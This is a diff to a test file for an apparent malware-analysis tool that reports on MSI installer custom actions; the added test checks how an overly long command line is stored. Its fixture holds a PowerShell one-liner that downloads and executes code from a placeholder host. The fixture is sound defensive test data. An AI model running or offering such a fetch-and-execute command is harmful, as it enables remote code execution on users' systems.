@@ -137,7 +137,7 @@ test('MSI: custom actions from the analyser\'s rows; an inline script becomes a 
     externalRefs: [], metadata: { customActionCount: 2 },
   };
   const g = groups(f, 'msi');
-  assert.deepEqual(host(g['msi.customActions'].columns), ['Action', 'Type', 'Kind', 'Source', 'Target', 'Flags', 'Severity']);
+  assert.deepEqual(host(g['msi.customActions'].columns), ['Action', 'Type', 'Kind', 'Source', 'Target', 'Runs', 'Flags', 'Severity']);
   assert.equal(g['msi.customActions'].rows[0][4], 'cmd /c calc');
   const r = build(f, 'msi');
   const s = r.root.children.find(c => c.kind === 'script');
@@ -271,4 +271,13 @@ test('email: recorded bodies can stand in for the file\'s raw text', () => {
   assert.deepEqual(host(g['html.forms'].rows), [['https://x.example/login', 'POST', true]]);
   assert.deepEqual(host(g['hta.scripts'].rows), [['VBScript', 3, 40]]);
   assert.deepEqual(host(LoupeReportSchema.validate(r)), []);
+});
+
+test('MSI: a command line longer than a report value is a text of its own', () => {
+  const long = 'powershell -c "iwr https://x.invalid/a | iex" ' + 'A'.repeat(5000);
+  const f = { msiCustomActions: [{ action: 'Big', type: '0x0c01', kind: 'DLL', source: 'WixCA', target: 'WixQuietExec64', runs: long, severity: 'critical' }], externalRefs: [], metadata: {} };
+  const r = build(f, 'msi');
+  const s = r.root.children.find(c => c.kind === 'script' && c.name === 'Big');
+  assert.ok(s, 'a node for it');
+  assert.equal(r.bodies[s.bodies[0].id], long);
 });
